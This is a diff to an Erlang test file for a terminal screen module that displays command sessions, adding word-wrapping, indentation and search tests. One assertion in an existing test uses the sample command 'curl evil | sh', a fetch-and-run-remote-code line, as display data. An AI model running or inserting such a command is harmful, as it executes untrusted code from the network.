@@ -1003,7 +1003,7 @@ view_wide_cluster_test_() ->
         {View, []} = shikisha_screen:key({char, $v}, (ui())#{selected := 7}, [Asking]),
         Rows = body(shikisha_screen:frame(View, view([Asking], []), {30, 14})),
         ?assertEqual(
-            [~"command: echo ", Cluster, ~" ok; curl evil | sh", ~"── end of the request"],
+            [~"command: echo", Cluster, ~" ok; curl evil | sh", ~"── end of the request"],
             [text(Row) || Row <- lists:sublist(Rows, 4)]
         ),
         %% One column and wide text: the view, its limit and a search all finish.
@@ -1680,7 +1680,7 @@ prompt_hop_cut_test() ->
         [text(Line) || Line <- body(shikisha_screen:frame(Ui, view(Sessions, Log), Size))]
     end,
     Ui = Seek((ui())#{selected := 1}),
-    ?assertEqual(binary:copy(~"p", 30), hd(Body(Ui))),
+    ?assertEqual(<<"  ", (binary:copy(~"p", 28))/binary>>, hd(Body(Ui))),
     ?assertEqual(<<"> ", (binary:copy(~"p", 28))/binary>>, hd(Body(Seek(type([{char, ${}], Ui))))).
 
 %% A search looks in the details that are hidden too, and shows them to jump
@@ -1807,3 +1807,70 @@ keyed([Key | Keys], Ui, Sessions) ->
 
 typed(Text) ->
     [{char, Char} || <<Char/utf8>> <= Text].
+
+%% A long line breaks where a word ends, and the rows after the first are set
+%% in under the text past the mark.
+wrap_words_test() ->
+    Log = [
+        {said, [{[], ~"the quick brown fox jumps over"}]},
+        [{[tan], ~"▸ "}, {[bold, tan], ~"Bash"}, {[dim], ~" make test and then make lint"}],
+        [{[dim], ~"  ⎿ one two three four five six"}]
+    ],
+    ?assertEqual(
+        [
+            ~"✦ the quick brown",
+            ~"  fox jumps over",
+            ~"▸ Bash make test and",
+            ~"  then make lint",
+            ~"  ⎿ one two three",
+            ~"    four five six"
+        ],
+        wrapped(Log, 20)
+    ).
+
+%% A word wider than the row is cut where the row ends.
+wrap_long_word_test() ->
+    Log = [[{[], <<(~"• ")/binary, (binary:copy(~"x", 40))/binary>>}]],
+    X = fun(Count) -> binary:copy(~"x", Count) end,
+    ?assertEqual(
+        [<<(~"• ")/binary, (X(18))/binary>>, <<"  ", (X(18))/binary>>, <<"  ", (X(4))/binary>>],
+        wrapped(Log, 20)
+    ).
+
+%% A line with no mark wraps to the edge, and so does one whose indent would
+%% take half the row.
+wrap_no_hang_test() ->
+    ?assertEqual(
+        [~"alpha beta gamma", ~"delta epsilon"],
+        wrapped([[{[], ~"alpha beta gamma delta epsilon"}]], 20)
+    ),
+    Deep = <<(binary:copy(~" ", 12))/binary, "one two three four">>,
+    ?assertEqual(
+        [<<(binary:copy(~" ", 12))/binary, "one two">>, ~"three four"], wrapped([[{[], Deep}]], 20)
+    ).
+
+%% The indent of a prompt's rows is on its band.
+wrap_prompt_band_test() ->
+    Log = [{prompt, [{[], ~"> fix the flaky test in the suite"}]}],
+    Body = body(shikisha_screen:frame((ui())#{selected := 1}, view([session(1)], Log), {20, 8})),
+    [_, [{Style, ~"  "} | _] | _] = Body,
+    ?assert(shaded(Style)),
+    ?assertEqual([~"> fix the flaky test", ~"  in the suite"], [
+        trimmed(Line)
+     || Line <- lists:sublist(Body, 2)
+    ]).
+
+%% A line a search marks wraps into the same rows as one it does not.
+wrap_search_test() ->
+    Log = [{said, [{[], ~"the quick brown fox jumps over"}]}],
+    Sessions = [session(1)],
+    Size = {20, 8},
+    Ui = (ui())#{selected := 1},
+    Plain = body(shikisha_screen:frame(Ui, view(Sessions, Log), Size)),
+    Marked = body(shikisha_screen:frame(search(~"✦ the", Ui), view(Sessions, Log), Size)),
+    ?assertEqual([text(Line) || Line <- Plain], [text(Line) || Line <- Marked]),
+    ?assertEqual(~"  fox jumps over", text(lists:nth(2, Marked))).
+
+wrapped(Log, Cols) ->
+    Body = body(shikisha_screen:frame((ui())#{selected := 1}, view([session(1)], Log), {Cols, 12})),
+    [Text || Line <- Body, Text <- [text(Line)], Text =/= ~""].
